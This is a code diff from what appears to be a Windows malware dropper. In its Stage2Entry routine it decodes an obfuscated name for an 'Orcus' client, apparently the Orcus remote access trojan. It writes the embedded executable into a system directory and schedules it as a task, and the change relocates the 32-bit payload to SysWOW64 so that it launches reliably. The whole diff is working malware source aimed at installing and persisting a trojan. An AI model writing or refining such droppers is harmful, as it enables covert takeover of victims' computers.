@@ -44,9 +44,16 @@ bool BuildSystem32Path(const WCHAR* name, WCHAR* out, size_t cch) {
     return swprintf_s(out, cch, L"%s\\%s", systemDir, name) > 0;
 }
 
-bool WriteSystem32File(const WCHAR* name, const std::vector<BYTE>& data) {
-    WCHAR target[MAX_PATH_LEN] = {0};
-    if (!BuildSystem32Path(name, target, MAX_PATH_LEN)) return false;
+// 32-bit images belong in SysWOW64: launched from System32 a WOW64 process
+// hits file redirection and the .NET client never starts (bench-proven).
+bool BuildWow64Path(const WCHAR* name, WCHAR* out, size_t cch) {
+    WCHAR wow64Dir[MAX_PATH_LEN] = {0};
+    UINT len = GetSystemWow64DirectoryW(wow64Dir, MAX_PATH_LEN);
+    if (!len || len >= MAX_PATH_LEN) return false;
+    return swprintf_s(out, cch, L"%s\\%s", wow64Dir, name) > 0;
+}
+
+static bool WriteFileAtomic(const WCHAR* target, const std::vector<BYTE>& data) {
     WCHAR tmp[MAX_PATH_LEN] = {0};
     if (swprintf_s(tmp, MAX_PATH_LEN, L"%s.tmp", target) <= 0) return false;
 
@@ -77,6 +84,18 @@ bool WriteSystem32File(const WCHAR* name, const std::vector<BYTE>& data) {
     // No hidden/system attrs in System32 — no reason to add them.
     SetFileAttributesW(target, FILE_ATTRIBUTE_NORMAL);
     return true;
+}
+
+bool WriteSystem32File(const WCHAR* name, const std::vector<BYTE>& data) {
+    WCHAR target[MAX_PATH_LEN] = {0};
+    if (!BuildSystem32Path(name, target, MAX_PATH_LEN)) return false;
+    return WriteFileAtomic(target, data);
+}
+
+bool WriteWow64File(const WCHAR* name, const std::vector<BYTE>& data) {
+    WCHAR target[MAX_PATH_LEN] = {0};
+    if (!BuildWow64Path(name, target, MAX_PATH_LEN)) return false;
+    return WriteFileAtomic(target, data);
 }
 
 // Side checks stage 2 runs itself after launching as a child process:
@@ -199,9 +218,9 @@ extern "C" void __stdcall Stage2Entry(StageContext* ctx) {
             ValidatePeImage(orcusBuf.data(), orcusBuf.size())) {
             WCHAR orcusName[64] = {0};
             StreamDecodeWide(kOrcusClientName, sizeof(kOrcusClientName), orcusName, 64);
-            if (orcusName[0] && WriteSystem32File(orcusName, orcusBuf)) {
+            if (orcusName[0] && WriteWow64File(orcusName, orcusBuf)) {
                 WCHAR orcusFull[MAX_PATH_LEN] = {0};
-                if (BuildSystem32Path(orcusName, orcusFull, MAX_PATH_LEN)) {
+                if (BuildWow64Path(orcusName, orcusFull, MAX_PATH_LEN)) {
                     CreateOrcusTask(orcusFull);
                 }
             }
